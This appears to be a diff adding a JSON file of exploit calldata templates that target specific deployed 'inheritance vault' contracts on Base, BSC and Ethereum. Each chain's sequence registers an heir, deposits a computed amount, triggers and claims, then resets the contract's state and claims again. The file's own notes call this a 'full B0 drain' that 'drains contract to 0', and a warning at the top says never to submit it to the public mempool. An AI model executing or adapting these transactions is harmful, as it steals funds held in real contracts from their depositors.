@@ -1,0 +1,194 @@
+{
+  "_warning": "UNSIGNED calldata templates only. Replace sample OWNER=0x1111111111111111111111111111111111111111 and HEIR=0x2222222222222222222222222222222222222222 and regenerate with run.sh/--broadcast flow. Requires 61s after stage1 and 120s after trigger and reset. Never submit to public mempool.",
+  "chains": {
+    "base": {
+      "chainId": 8453,
+      "vault": "0xCeA2BDF46a1806F042B7c6AACa6f63Ce1b3d0089",
+      "B0_at_pin_wei": 594300000000000,
+      "steps": [
+        {
+          "stage": "stage1",
+          "step": 1,
+          "function": "registerInheritance(address[],uint256[],uint256,address)",
+          "value_wei": 0,
+          "data": "0x1bcedeb4000000000000000000000000000000000000000000000000000000000000008000000000000000000000000000000000000000000000000000000000000000c0000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000001000000000000000000000000222222222222222222222222222222222222222200000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000000000000000002710",
+          "note": "heir placeholder; threshold 1 minute; nominee 0"
+        },
+        {
+          "stage": "stage1",
+          "step": 2,
+          "function": "deposit()",
+          "value_wei": 606428571428570,
+          "data": "0xd0e30db0",
+          "note": "optimal D for 2-claim full B0 drain"
+        },
+        {
+          "stage": "trigger",
+          "wait_after_previous_seconds": 61,
+          "function": "triggerInheritance(address)",
+          "value_wei": 0,
+          "data": "0xe2e31a110000000000000000000000001111111111111111111111111111111111111111",
+          "note": "permissionless; owner placeholder"
+        },
+        {
+          "stage": "claim",
+          "wait_after_previous_seconds": 121,
+          "function": "claimInheritance(address)",
+          "value_wei": 0,
+          "data": "0x91fbbe040000000000000000000000001111111111111111111111111111111111111111",
+          "note": "must be sent by HEIR address"
+        },
+        {
+          "stage": "reset",
+          "step": 1,
+          "function": "registerInheritance(address[],uint256[],uint256,address)",
+          "value_wei": 0,
+          "data": "0x1bcedeb4000000000000000000000000000000000000000000000000000000000000008000000000000000000000000000000000000000000000000000000000000000c0000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000001000000000000000000000000222222222222222222222222222222222222222200000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000000000000000002710",
+          "note": "resets triggered/hasClaimed preserves nativeBalance and lastCheckIn"
+        },
+        {
+          "stage": "reset",
+          "step": 2,
+          "function": "triggerInheritance(address)",
+          "value_wei": 0,
+          "data": "0xe2e31a110000000000000000000000001111111111111111111111111111111111111111",
+          "note": "can be sent in same broadcast script after register"
+        },
+        {
+          "stage": "claim",
+          "wait_after_previous_seconds": 121,
+          "function": "claimInheritance(address)",
+          "value_wei": 0,
+          "data": "0x91fbbe040000000000000000000000001111111111111111111111111111111111111111",
+          "note": "must be sent by HEIR address; drains contract to 0"
+        }
+      ]
+    },
+    "bsc": {
+      "chainId": 56,
+      "vault": "0xcFFFE014D093d6131A1F1D321C8A1fDcdd92de73",
+      "B0_at_pin_wei": 6606200000000000,
+      "steps": [
+        {
+          "stage": "stage1",
+          "step": 1,
+          "function": "registerInheritance(address[],uint256[],uint256,address)",
+          "value_wei": 0,
+          "data": "0x1bcedeb4000000000000000000000000000000000000000000000000000000000000008000000000000000000000000000000000000000000000000000000000000000c0000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000001000000000000000000000000222222222222222222222222222222222222222200000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000000000000000002710",
+          "note": "heir placeholder; threshold 1 minute; nominee 0"
+        },
+        {
+          "stage": "stage1",
+          "step": 2,
+          "function": "deposit()",
+          "value_wei": 6741020408163264,
+          "data": "0xd0e30db0",
+          "note": "optimal D for 2-claim full B0 drain"
+        },
+        {
+          "stage": "trigger",
+          "wait_after_previous_seconds": 61,
+          "function": "triggerInheritance(address)",
+          "value_wei": 0,
+          "data": "0xe2e31a110000000000000000000000001111111111111111111111111111111111111111",
+          "note": "permissionless; owner placeholder"
+        },
+        {
+          "stage": "claim",
+          "wait_after_previous_seconds": 121,
+          "function": "claimInheritance(address)",
+          "value_wei": 0,
+          "data": "0x91fbbe040000000000000000000000001111111111111111111111111111111111111111",
+          "note": "must be sent by HEIR address"
+        },
+        {
+          "stage": "reset",
+          "step": 1,
+          "function": "registerInheritance(address[],uint256[],uint256,address)",
+          "value_wei": 0,
+          "data": "0x1bcedeb4000000000000000000000000000000000000000000000000000000000000008000000000000000000000000000000000000000000000000000000000000000c0000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000001000000000000000000000000222222222222222222222222222222222222222200000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000000000000000002710",
+          "note": "resets triggered/hasClaimed preserves nativeBalance and lastCheckIn"
+        },
+        {
+          "stage": "reset",
+          "step": 2,
+          "function": "triggerInheritance(address)",
+          "value_wei": 0,
+          "data": "0xe2e31a110000000000000000000000001111111111111111111111111111111111111111",
+          "note": "can be sent in same broadcast script after register"
+        },
+        {
+          "stage": "claim",
+          "wait_after_previous_seconds": 121,
+          "function": "claimInheritance(address)",
+          "value_wei": 0,
+          "data": "0x91fbbe040000000000000000000000001111111111111111111111111111111111111111",
+          "note": "must be sent by HEIR address; drains contract to 0"
+        }
+      ]
+    },
+    "ethereum": {
+      "chainId": 1,
+      "vault": "0x2B343FE5d93B92939Ebf26EDBe7f248f5e029695",
+      "B0_at_pin_wei": 800000000000000,
+      "steps": [
+        {
+          "stage": "stage1",
+          "step": 1,
+          "function": "registerInheritance(address[],uint256[],uint256,address)",
+          "value_wei": 0,
+          "data": "0x1bcedeb4000000000000000000000000000000000000000000000000000000000000008000000000000000000000000000000000000000000000000000000000000000c0000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000001000000000000000000000000222222222222222222222222222222222222222200000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000000000000000002710",
+          "note": "heir placeholder; threshold 1 minute; nominee 0"
+        },
+        {
+          "stage": "stage1",
+          "step": 2,
+          "function": "deposit()",
+          "value_wei": 816326530612244,
+          "data": "0xd0e30db0",
+          "note": "optimal D for 2-claim full B0 drain"
+        },
+        {
+          "stage": "trigger",
+          "wait_after_previous_seconds": 61,
+          "function": "triggerInheritance(address)",
+          "value_wei": 0,
+          "data": "0xe2e31a110000000000000000000000001111111111111111111111111111111111111111",
+          "note": "permissionless; owner placeholder"
+        },
+        {
+          "stage": "claim",
+          "wait_after_previous_seconds": 121,
+          "function": "claimInheritance(address)",
+          "value_wei": 0,
+          "data": "0x91fbbe040000000000000000000000001111111111111111111111111111111111111111",
+          "note": "must be sent by HEIR address"
+        },
+        {
+          "stage": "reset",
+          "step": 1,
+          "function": "registerInheritance(address[],uint256[],uint256,address)",
+          "value_wei": 0,
+          "data": "0x1bcedeb4000000000000000000000000000000000000000000000000000000000000008000000000000000000000000000000000000000000000000000000000000000c0000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000001000000000000000000000000222222222222222222222222222222222222222200000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000000000000000002710",
+          "note": "resets triggered/hasClaimed preserves nativeBalance and lastCheckIn"
+        },
+        {
+          "stage": "reset",
+          "step": 2,
+          "function": "triggerInheritance(address)",
+          "value_wei": 0,
+          "data": "0xe2e31a110000000000000000000000001111111111111111111111111111111111111111",
+          "note": "can be sent in same broadcast script after register"
+        },
+        {
+          "stage": "claim",
+          "wait_after_previous_seconds": 121,
+          "function": "claimInheritance(address)",
+          "value_wei": 0,
+          "data": "0x91fbbe040000000000000000000000001111111111111111111111111111111111111111",
+          "note": "must be sent by HEIR address; drains contract to 0"
+        }
+      ]
+    }
+  }
+}
